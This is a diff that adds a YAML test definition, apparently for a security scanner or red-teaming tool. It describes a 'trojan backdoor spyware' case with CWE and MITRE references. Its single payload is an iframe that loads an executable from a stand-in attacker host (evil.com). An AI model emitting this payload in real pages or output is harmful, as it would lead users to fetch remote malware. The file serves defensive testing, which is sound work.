@@ -1,0 +1,11 @@
+name: "TROJAN_BACKDOOR_SPYWARE"
+description: >
+  Attempts to load remote malware.
+cwe: "Download of Code Without Integrity Check (CWE-494)"
+mitre_ttps:
+  - "T1105: Ingress Tool Transfer"
+  - "T1204: User Execution"
+payloads:
+  - id: trojan_backdoor_spyware
+    payload: "<iframe src='http://evil.com/backdoor.exe'>"
+    description: Attempts to load remote malware.
